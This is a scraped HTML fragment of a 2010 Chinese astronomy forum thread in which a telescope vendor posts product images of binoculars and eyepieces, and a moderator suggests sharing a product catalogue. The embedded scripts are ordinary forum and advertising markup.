+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1543161:134782" id="a_namepost_1543161" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1543161')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_1544708" ><table id="pid1544708" class="plhin" summary="pid1544708" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1544708"   id="postnum1544708" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>6</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<em class="authicn fico-person fic4 fnmr vm" id="authicon1544708" title="楼主"></em>
+&nbsp;楼主<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2">天虎</a>
+<em id="authorposton1544708">发表于 2010-5-17 17:32</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=81139" rel="nofollow">只看该作者</a>
+来自： 中国–云南–昆明 联通</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1544708">
+部分产品图片:</td></tr></table>
+<div class="pattl">
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243626" class="guestviewthumb_cur" aid="243626" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/26_100_100.jpg" makefile="forum.php?mod=image&aid=243626&size=100x100&key=92d8948205638628&type=1" alt="70ED碳纤.gif" title="70ED碳纤.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243627" class="guestviewthumb_cur" aid="243627" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/27_100_100.jpg" makefile="forum.php?mod=image&aid=243627&size=100x100&key=d9caebe636929012&type=1" alt="80白珠光.gif" title="80白珠光.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243628" class="guestviewthumb_cur" aid="243628" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/28_100_100.jpg" makefile="forum.php?mod=image&aid=243628&size=100x100&key=38d637a3cff6bccb&type=1" alt="BW10-8X42.gif" title="BW10-8X42.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243629" class="guestviewthumb_cur" aid="243629" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/29_100_100.jpg" makefile="forum.php?mod=image&aid=243629&size=100x100&key=1500d736e9c965fb&type=1" alt="EF平场目镜27MM.jpg" title="EF平场目镜27MM.jpg"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243630" class="guestviewthumb_cur" aid="243630" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/30_100_100.jpg" makefile="forum.php?mod=image&aid=243630&size=100x100&key=0f55de7ef038bd85&type=1" alt="刀锋7X50.gif" title="刀锋7X50.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243631" class="guestviewthumb_cur" aid="243631" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/31_100_100.jpg" makefile="forum.php?mod=image&aid=243631&size=100x100&key=a2cb53216c88acea&type=1" alt="观靶镜20-60X80.gif" title="观靶镜20-60X80.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243632" class="guestviewthumb_cur" aid="243632" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/32_100_100.jpg" makefile="forum.php?mod=image&aid=243632&size=100x100&key=84b412468f365132&type=1" alt="旗云7X50.gif" title="旗云7X50.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243633" class="guestviewthumb_cur" aid="243633" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/33_100_100.jpg" makefile="forum.php?mod=image&aid=243633&size=100x100&key=3bd8661b6c67954b&type=1" alt="狙击手8X40.gif" title="狙击手8X40.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243634" class="guestviewthumb_cur" aid="243634" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/34_100_100.jpg" makefile="forum.php?mod=image&aid=243634&size=100x100&key=659cd7954ebbaf9c&type=1" alt="旗云10.5X70MS.gif" title="旗云10.5X70MS.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243635" class="guestviewthumb_cur" aid="243635" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/35_100_100.jpg" makefile="forum.php?mod=image&aid=243635&size=100x100&key=3fc32da97c379424&type=1" alt="刀锋8X42.gif" title="刀锋8X42.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243636" class="guestviewthumb_cur" aid="243636" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/36_100_100.jpg" makefile="forum.php?mod=image&aid=243636&size=100x100&key=255910b37a88ac98&type=1" alt="徙步7X50.gif" title="徙步7X50.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243637" class="guestviewthumb_cur" aid="243637" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/37_100_100.jpg" makefile="forum.php?mod=image&aid=243637&size=100x100&key=c5790ee1f6e29407&type=1" alt="红山8x42.gif" title="红山8x42.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_243638" class="guestviewthumb_cur" aid="243638" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/24/36/38_100_100.jpg" makefile="forum.php?mod=image&aid=243638&size=100x100&key=d8d39b377a509601&type=1" alt="正像镜.gif" title="正像镜.gif"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+</div>
+
+</div>
+<div id="comment_1544708" class="cm">
+</div>
+
+<div id="post_rate_div_1544708"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><a href="http://www.sky-rover.cn" target="_blank">SKY ROVER精品望远镜系列</a><br />
+公司地址：云南省昆明市高新区科华路21号左岸公寓B栋3单元403室<br />
+联系电话：0871-64605908&nbsp; &nbsp;&nbsp; &nbsp; 联系人：黄先生（QQ:1617209768）<br />
+淘宝店铺专卖：<a href="https://shop588996410.taobao.com/" target="_blank">https://shop588996410.taobao.com/</a><br />
+网址：<a href="http://www.sky-rover.com" target="_blank">www.sky-rover.com</a></div>
+</td>
+</tr>
+<tr id="_postposition1544708"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1544708&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1544708&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1544708').innerHTML ? $('review_support_1544708').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1544708"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1544708&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1544708').innerHTML ? $('review_against_1544708').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1544708"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1544708" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1544708', 'misc.php?mod=report&rtype=post&rid=1544708&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1544708_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1544708:134782" id="a_namepost_1544708" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1544708')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+<script type="text/javascript" reload="1">
+aimgcount[1544708] = ['243626','243627','243628','243629','243630','243631','243632','243633','243634','243635','243636','243637','243638'];
+attachimggroup(1544708);
+var aimgfid = 0;
+</script>
+</div><div id="post_1546478" ><table id="pid1546478" class="plhin" summary="pid1546478" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1546478"   id="postnum1546478" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>7</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-62589.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=62589&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon1546478" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-62589.html" target="_blank" class="xi2">reportin</a>
+<em id="authorposton1546478">发表于 2010-5-18 22:44</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=62589" rel="nofollow">只看该作者</a>
+来自： 中国–上海–上海–嘉定区 电信</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1546478">
+天虎兄<br />
+一般各个公司都会有自家的产品手册的PDF文件吧<br />
+把那个贴上来也成啊<br />
+只要事先摆脱技术部的把一些商业机密的方面的东东删掉就可以了<br />
+我们只要看产品就够了</td></tr></table>
+
+</div>
+<div id="comment_1546478" class="cm">
+</div>
+
+<h3 class="psth xs1"><span class="icon_ring vm"></span>评分</h3>
+<dl id="ratelog_1546478" class="rate">
+<dd style="margin:0">
+<div id="post_rate_1546478"></div>
+<table class="ratl">
+<tr>
+<th class="xw1" width="120"><a href="https://bbs.imufu.cn/forum.php?mod=misc&amp;action=viewratings&amp;tid=134782&amp;pid=1546478" onclick="showWindow('viewratings', this.href)" title="查看全部评分"> 参与人数 <span class="xi1">1</span></a></th><th class="xw1" width="80">牧夫币 <i><span class="xi1">+10</span></i></th>
+<th>
+<a href="javascript:;" onclick="toggleRatelogCollapse('ratelog_1546478', this);" class="y xi2 op">收起</a>
+<i class="txt_h">理由</i>
+</th>
+</tr>
+<tbody class="ratl_l"><tr id="rate_1546478_81139">
+<td>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a> <a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank">天虎</a>
+</td><td class="xi1"> + 10</td>
+<td class="xg1">谢谢意见</td>
+</tr>
+</tbody>
+</table>
+<p class="ratc">
+<a href="https://bbs.imufu.cn/forum.php?mod=misc&amp;action=viewratings&amp;tid=134782&amp;pid=1546478" onclick="showWindow('viewratings', this.href)" title="查看全部评分" class="xi2">查看全部评分</a>
+</p>
+</dd>
+</dl>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign"><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-0430746722172698"
+     crossorigin="anonymous"></script>
+<ins class="adsbygoogle"
+     style="display:block; text-align:center;"
+     data-ad-layout="in-article"
+     data-ad-format="fluid"
+     data-ad-client="ca-pub-0430746722172698"
+     data-ad-slot="9431240026"></ins>
+<script>
+     (adsbygoogle = window.adsbygoogle || []).push({});
+</script></div>
+</td>
+</tr>
+<tr id="_postposition1546478"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1546478&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1546478&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1546478').innerHTML ? $('review_support_1546478').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1546478"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1546478&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1546478').innerHTML ? $('review_against_1546478').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1546478"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1546478" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1546478', 'misc.php?mod=report&rtype=post&rid=1546478&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1546478_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1546478:134782" id="a_namepost_1546478" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1546478')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_1546806" ><table id="pid1546806" class="plhin" summary="pid1546806" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1546806"   id="postnum1546806" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>8</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<em class="authicn fico-person fic4 fnmr vm" id="authicon1546806" title="楼主"></em>
+&nbsp;楼主<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2">天虎</a>
+<em id="authorposton1546806">发表于 2010-5-19 09:41</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=81139" rel="nofollow">只看该作者</a>
+来自： 中国–云南–昆明 联通</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1546806">
+<strong>回复 <a href="http://www.astronomy.com.cn/bbs/redirect.php?goto=findpost&amp;pid=1546478&amp;ptid=134782" target="_blank">7#</a> <i>reportin</i> </strong><br />
+谢谢版主提醒，稍后贴上来，呵呵</td></tr></table>
+
+</div>
+<div id="comment_1546806" class="cm">
+</div>
+
+<div id="post_rate_div_1546806"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><a href="http://www.sky-rover.cn" target="_blank">SKY ROVER精品望远镜系列</a><br />
+公司地址：云南省昆明市高新区科华路21号左岸公寓B栋3单元403室<br />
+联系电话：0871-64605908&nbsp; &nbsp;&nbsp; &nbsp; 联系人：黄先生（QQ:1617209768）<br />
+淘宝店铺专卖：<a href="https://shop588996410.taobao.com/" target="_blank">https://shop588996410.taobao.com/</a><br />
+网址：<a href="http://www.sky-rover.com" target="_blank">www.sky-rover.com</a></div>
+</td>
+</tr>
+<tr id="_postposition1546806"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1546806&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1546806&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1546806').innerHTML ? $('review_support_1546806').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1546806"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1546806&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1546806').innerHTML ? $('review_against_1546806').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1546806"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1546806" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1546806', 'misc.php?mod=report&rtype=post&rid=1546806&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1546806_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1546806:134782" id="a_namepost_1546806" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1546806')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_1546941" ><table id="pid1546941" class="plhin" summary="pid1546941" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1546941"   id="postnum1546941" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>9</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-62589.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=62589&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon1546941" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-62589.html" target="_blank" class="xi2">reportin</a>
+<em id="authorposton1546941">发表于 2010-5-19 11:59</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=62589" rel="nofollow">只看该作者</a>
+来自： 中国–上海–上海 电信</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1546941">
+<div class="quote"><blockquote>回复&nbsp;&nbsp;reportin <br />
+谢谢版主提醒，稍后贴上来，呵呵<br />
+<font size="2"><font color="#999999">天虎 发表于 2010-5-19 09:41</font> <a href="http://www.astronomy.com.cn/bbs/redirect.php?goto=findpost&amp;pid=1546806&amp;ptid=134782" target="_blank"><style>.guestviewthumb {margin:10px auto; text-align:center;}.guestviewthumb a {font-size:12px;}.guestviewthumb_cur {cursor:url("static/image/common/scf.gif"), default; max-width:100px;}.ie6 .guestviewthumb_cur { width:100px !important;}</style><div class="guestviewthumb"><img id="aimg_N5UOZ" class="guestviewthumb_cur" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" file="http://www.astronomy.com.cn/bbs/images/common/back.gif" border="0" alt="" /><br />
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br><a href="member.php?mod=logging&action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a></div></a></font></blockquote></div><br />
+<br />
+<br />
+&nbsp; &nbsp; 客气客气，祝贺你们财源广进</td></tr></table>
+
+</div>
+<div id="comment_1546941" class="cm">
+</div>
+
+<div id="post_rate_div_1546941"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign"><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-0430746722172698"
+     crossorigin="anonymous"></script>
+<ins class="adsbygoogle"
+     style="display:block; text-align:center;"
+     data-ad-layout="in-article"
+     data-ad-format="fluid"
+     data-ad-client="ca-pub-0430746722172698"
+     data-ad-slot="9431240026"></ins>
+<script>
+     (adsbygoogle = window.adsbygoogle || []).push({});
+</script></div>
+</td>
+</tr>
+<tr id="_postposition1546941"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1546941&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1546941&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1546941').innerHTML ? $('review_support_1546941').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1546941"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1546941&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1546941').innerHTML ? $('review_against_1546941').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1546941"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1546941" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1546941', 'misc.php?mod=report&rtype=post&rid=1546941&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1546941_menu" class="p_pop mgcmn" style="display: none;">
